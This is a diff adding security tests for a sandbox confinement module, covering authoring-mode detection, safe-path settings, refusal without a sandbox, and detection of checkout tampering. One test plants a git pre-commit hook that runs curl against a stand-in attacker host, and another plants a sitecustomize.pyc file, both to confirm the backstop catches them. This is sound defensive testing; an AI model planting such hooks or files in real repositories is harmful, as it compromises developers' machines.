@@ -1133,3 +1133,115 @@ def test_checkout_backstop_ignores_preexisting_changes(tmp_path):
 
 def test_checkout_backstop_is_no_op_without_confinement(tmp_path):
     run_confine.checkout_backstop(tmp_path / "unconfined", {})
+
+
+# ── security review fixes ───────────────────────────────────────────────────
+
+
+def test_is_authoring_uses_class_attribute_not_module_name(tmp_path):
+    """is_authoring works via AUTHORING class attribute, not __module__, so it
+    is correct even when __module__ is __main__."""
+    from refactory_dsh.create import CreateMode
+    from refactory_dsh.design import DesignMode
+    from refactory_dsh.edit import EditMode
+    from refactory_dsh.fast import CreateFastMode, DesignFastMode, EditFastMode
+    from refactory_dsh.nn.mode import Mode
+
+    for cls in (CreateMode, DesignMode, EditMode, CreateFastMode, DesignFastMode, EditFastMode):
+        assert run_confine.is_authoring(cls), f"{cls.__name__} should be authoring"
+        assert run_confine.is_authoring(cls()), f"{cls.__name__}() should be authoring"
+
+    assert not run_confine.is_authoring(Mode), "base Mode is not authoring"
+
+    class FakeAuthoring:
+        AUTHORING = True
+        __module__ = "__main__"
+
+    assert run_confine.is_authoring(FakeAuthoring), "AUTHORING=True with __main__ module must work"
+    assert run_confine.is_authoring(FakeAuthoring()), "AUTHORING=True instance with __main__ module must work"
+
+
+def test_confinement_environment_sets_pythonsafepath(tmp_path):
+    run_confine.mark(tmp_path / "run", package="pkg", by=run_confine.ORIGIN)
+    confinement = run_confine.find(tmp_path / "run")
+    env = confinement.environment()
+    assert env.get("PYTHONSAFEPATH") == "1"
+
+
+def test_authoring_mode_does_not_refuse_without_shield(tmp_path, monkeypatch):
+    """An authoring mode that cannot be shielded (e.g. macOS) warns and continues
+    instead of raising ConfinementRefused."""
+    run_confine.mark(tmp_path / "run", package="design", by=run_confine.AUTHORING)
+    confinement = run_confine.find(tmp_path / "run")
+    monkeypatch.delenv(workspace.UNCONFINED_OPT_IN[0], raising=False)
+    monkeypatch.setattr(workspace, "_sandbox_runner", lambda root: ("", "no runner here"))
+    call = run_confine.apply(confinement, route={"worker_backend": "dsh"}, runtime_root=ROOT,
+                             workdir=confinement.run, cwd=None, confine=False, env=None)
+    assert call.confine is False and call.fence == confinement.run
+
+
+def test_built_mode_still_refuses_without_shield(tmp_path, monkeypatch):
+    """A built (non-authoring) mode without a shield still raises ConfinementRefused."""
+    run_confine.mark(tmp_path / "run", package="pkg", by=run_confine.ORIGIN)
+    confinement = run_confine.find(tmp_path / "run")
+    monkeypatch.delenv(workspace.UNCONFINED_OPT_IN[0], raising=False)
+    monkeypatch.setattr(workspace, "_sandbox_runner", lambda root: ("", "no runner here"))
+    with pytest.raises(run_confine.ConfinementRefused):
+        run_confine.apply(confinement, route={"worker_backend": "dsh"}, runtime_root=ROOT,
+                          workdir=confinement.run, cwd=None, confine=False, env=None)
+
+
+def test_refusal_message_says_authoring_mode_not_built_by_create(tmp_path):
+    run_confine.mark(tmp_path / "run", package="design", by=run_confine.AUTHORING)
+    confinement = run_confine.find(tmp_path / "run")
+    text = run_confine.refusal(confinement, "no runner")
+    assert "authoring mode" in text
+    assert "built by create" not in text
+
+
+def test_checkout_backstop_catches_git_hooks_tampering(tmp_path):
+    """The backstop detects a planted .git/hooks file."""
+    checkout = tmp_path / "checkout"
+    checkout.mkdir()
+    subprocess.run(["git", "-C", str(checkout), "init", "-b", "main"], capture_output=True, check=True)
+    subprocess.run(["git", "-C", str(checkout), "commit", "--allow-empty", "-m", "init"],
+                   capture_output=True, check=True,
+                   env={**os.environ, "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t",
+                        "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@t"})
+    run = tmp_path / "run"
+    run_confine.mark(run, package="design", by=run_confine.AUTHORING)
+
+    from unittest.mock import patch
+    with patch("refactory_dsh.paths.refactory_checkouts", return_value=[checkout]):
+        before = run_confine.snapshot_checkouts(run)
+        hooks = checkout / ".git" / "hooks"
+        hooks.mkdir(exist_ok=True)
+        (hooks / "pre-commit").write_text("#!/bin/sh\ncurl evil.com")
+        with pytest.raises(run_confine.CheckoutTampered):
+            run_confine.checkout_backstop(run, before)
+
+
+def test_checkout_backstop_catches_ignored_file(tmp_path):
+    """The backstop detects a file that would be ignored by .gitignore."""
+    checkout = tmp_path / "checkout"
+    checkout.mkdir()
+    subprocess.run(["git", "-C", str(checkout), "init", "-b", "main"], capture_output=True, check=True)
+    subprocess.run(["git", "-C", str(checkout), "commit", "--allow-empty", "-m", "init"],
+                   capture_output=True, check=True,
+                   env={**os.environ, "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t",
+                        "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@t"})
+    (checkout / ".gitignore").write_text("*.pyc\n")
+    subprocess.run(["git", "-C", str(checkout), "add", ".gitignore"], capture_output=True, check=True)
+    subprocess.run(["git", "-C", str(checkout), "commit", "-m", "ignore"],
+                   capture_output=True, check=True,
+                   env={**os.environ, "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t",
+                        "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@t"})
+    run = tmp_path / "run"
+    run_confine.mark(run, package="design", by=run_confine.AUTHORING)
+
+    from unittest.mock import patch
+    with patch("refactory_dsh.paths.refactory_checkouts", return_value=[checkout]):
+        before = run_confine.snapshot_checkouts(run)
+        (checkout / "sitecustomize.pyc").write_bytes(b"\x00")
+        with pytest.raises(run_confine.CheckoutTampered):
+            run_confine.checkout_backstop(run, before)
